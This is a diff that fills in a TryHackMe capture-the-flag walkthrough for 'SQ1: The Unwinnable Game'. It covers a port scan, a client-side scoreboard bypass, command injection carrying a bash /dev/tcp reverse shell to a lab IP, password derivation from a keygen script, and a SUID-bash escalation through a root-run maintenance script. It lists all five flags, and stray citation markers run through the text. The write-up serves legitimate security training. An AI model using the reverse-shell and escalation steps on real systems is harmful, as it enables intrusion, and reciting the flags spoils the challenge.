@@ -1,4 +1,3 @@
-# TryHackme-Report
 # Lab 5: Penetration Testing Walkthrough — SQ1: The Unwinnable Game
 
 ## 1. Target Information
@@ -6,8 +5,8 @@
 * **Room Name:** SQ1: The Unwinnable Game
 * **Room URL:** `https://tryhackme.com/room/sq1theunwinnablegame`
 * **Difficulty:** Easy
-* **Target IP:** `<TARGET_IP>`
-* **Operating System:** Linux (Ubuntu)
+* **Target IP:** `10.48.187.144`
+* **Operating System:** Linux (Ubuntu)[cite: 7]
 
 ---
 
@@ -23,56 +22,70 @@ This assessment followed a standard penetration testing lifecycle:
 ## 3. Step-by-Step Walkthrough
 
 ### Phase 1: Reconnaissance & Enumeration
-Performed a full TCP port scan using Nmap to discover all exposed services:
+Performed a TCP port scan using Nmap against `10.48.187.144` to discover exposed services[cite: 7]:
 
 ```bash
-nmap -sC -sV -p- <TARGET_IP>
+nmap 10.48.187.144
 ```
 
 * **Findings:**
-  * Summarize the open ports and services discovered (e.g., SSH on port 22, web server on port `<PORT>`).
+  * `22/tcp` — `ssh` (open)
+  * `31337/tcp` — `Elite` / HTTP web portal ("The Yeti's Ransom Portal")[cite: 7, 8]
 
-![Nmap Scan Output](screenshots/01_nmap_scan.png)
+![Nmap Scan Output](<screenshots/Screenshot 2026-12-06 222058.png>)[cite: 7]
 
 ---
 
 ### Phase 2: Initial Foothold (Flag 1 & Flag 2)
-Navigated to the web application and inspected the client-side source code and network requests using Browser Developer Tools (`F12`).
+Navigated to `http://10.48.187.144:31337` and inspected the client-side game/requests rather than playing the unwinnable click game normally[cite: 8, 9].
 
-* **Vulnerability Identified:** Briefly explain how the game/endpoint validated scores or handled user input.
-* **Exploitation:** Detail the steps or payload used to bypass the game logic and obtain initial shell access.
+* **Vulnerability Identified:** Client-side score trust / scoreboard bypass led to `/vault` (`http://10.48.187.144:31337/vault`), exposing Flag 1, and command injection in the **File recovery** household input field allowed remote code execution as the `relay` user[cite: 9, 10].
+* **Exploitation:** Submitted a reverse shell payload in the file recovery input field while listening with Netcat on `12345`[cite: 10, 11]:
 
 ```bash
-# Paste the command or payload used for initial access
+# AttackBox listener
+nc -l -p 12345
 ```
 
-![Web Inspection and Initial Foothold](screenshots/02_foothold.png)
+```bash
+# Reverse shell payload injected via the File recovery field
+bash -i >& /dev/tcp/10.48.164.248/12345 0>&1
+```
 
-* **Flag 1:** `THM{...}`
-* **Flag 2:** `THM{...}`
+![Yeti Ransom Portal](<screenshots/Screenshot 2026-12-06 222214.png>)[cite: 8]
+![Vault Flag 1](<screenshots/Screenshot 2026-12-06 222420.png>)[cite: 9]
+![File Recovery Payload and Shell ID](<screenshots/Screenshot 2026-12-06 223611.png>)[cite: 10]
+![User Flag 2](<screenshots/Screenshot 2026-12-06 223735.png>)[cite: 11]
+
+* **Flag 1:** `THM{never_trust_a_client_side_scoreboard}`[cite: 9, 10]
+* **Flag 2:** `THM{the_stream_gives_up_its_files}`[cite: 11]
 
 ---
 
 ### Phase 3: Lateral Movement (Flag 3 & Flag 4)
-Once on the system, enumerated user directories, hidden files, and command history to escalate privileges horizontally.
+Enumerated directories on the target and checked `/opt/cypher-stream` to find additional flags and credentials for the `operator` account[cite: 12, 13, 14].
 
 ```bash
-# Paste key enumeration commands used (e.g., ls -la, cat .bash_history)
+cd /opt/cypher-stream
+cat flag_enum.txt
+cat keygen.py
+python3 keygen.py
+su operator
 ```
 
-* **Findings:** Explain what credentials, scripts, or configuration files were discovered and how they granted access to the next user (`operator`).
+* **Findings:** Read `flag_enum.txt` for Flag 3, inspected `keygen.py` to see how `operator_password()` derives the `operator` password from the hostname and `ROTATION_SALT`, ran `python3 keygen.py` to generate the password (`88986b5ea2e6d9c5`), switched to `operator`, and read `~/operator.txt` for Flag 4[cite: 12, 13, 14].
 
-![Lateral Movement](screenshots/03_lateral_movement.png)
+![Enumeration and Flag 3](<screenshots/Screenshot 2026-12-06 223958.png>)[cite: 12]
+![Keygen Script](<screenshots/Screenshot 2026-12-06 224110.png>)[cite: 13]
+![Operator Shell and Flag 4](<screenshots/Screenshot 2026-12-06 224342.png>)[cite: 14]
 
-* **Flag 3:** `THM{...}`
-* **Flag 4:** `THM{...}`
+* **Flag 3:** `THM{the_key_was_hiding_in_the_comments}`[cite: 12]
+* **Flag 4:** `THM{same_recipe_every_time}`[cite: 14]
 
 ---
 
 ### Phase 4: Privilege Escalation to Root (Flag 5)
-Enumerated processes and scheduled tasks running as `root`, identifying an automated task executing scripts inside `~/maintenance/`.
-
-* **Exploitation:** Created a malicious script (`pwn.sh`) to copy `/bin/bash` to `/tmp/rb` with the SUID bit (`4755`) enabled, allowing privilege escalation to `root`:
+As `operator`, created `~/maintenance/pwn.sh` to create a SUID bash binary (`/tmp/rb`) and copy `/root/root.txt` to `/tmp/root.txt` once the maintenance script runs[cite: 4, 15].
 
 ```bash
 mkdir -p ~/maintenance
@@ -86,7 +99,7 @@ EOF
 chmod +x ~/maintenance/pwn.sh
 ```
 
-Once the automated job executed `pwn.sh`, spawned a privileged root shell and retrieved the final flag:
+After execution created `/tmp/rb`, launched the privileged shell and read the final flag[cite: 15]:
 
 ```bash
 /tmp/rb -p
@@ -94,9 +107,10 @@ id
 cat /tmp/root.txt
 ```
 
-![Root Privilege Escalation](screenshots/04_root_flag.png)
+![Initial pwn.sh Command Entry](<screenshots/Screenshot 2026-12-06 225437.png>)[cite: 5]
+![Root Privilege Escalation and Flag 5](<screenshots/Screenshot 2026-12-06 225659.png>)[cite: 15]
 
-* **Flag 5 (Root):** `THM{...}`
+* **Flag 5 (Root):** `THM{the_yeti_trusted_too_soon}`[cite: 15]
 
 ---
 
@@ -104,8 +118,8 @@ cat /tmp/root.txt
 
 | Milestone | Flag Value |
 | :--- | :--- |
-| **Flag 1** | `THM{...}` |
-| **Flag 2** | `THM{...}` |
-| **Flag 3** | `THM{...}` |
-| **Flag 4** | `THM{...}` |
-| **Flag 5 (Root)** | `THM{...}` |
+| **Flag 1** | `THM{never_trust_a_client_side_scoreboard}` |
+| **Flag 2** | `THM{the_stream_gives_up_its_files}` |
+| **Flag 3** | `THM{the_key_was_hiding_in_the_comments}` |
+| **Flag 4** | `THM{same_recipe_every_time}` |
+| **Flag 5 (Root)** | `THM{the_yeti_trusted_too_soon}`[cite: 9, 10, 11, 12, 14, 15] |
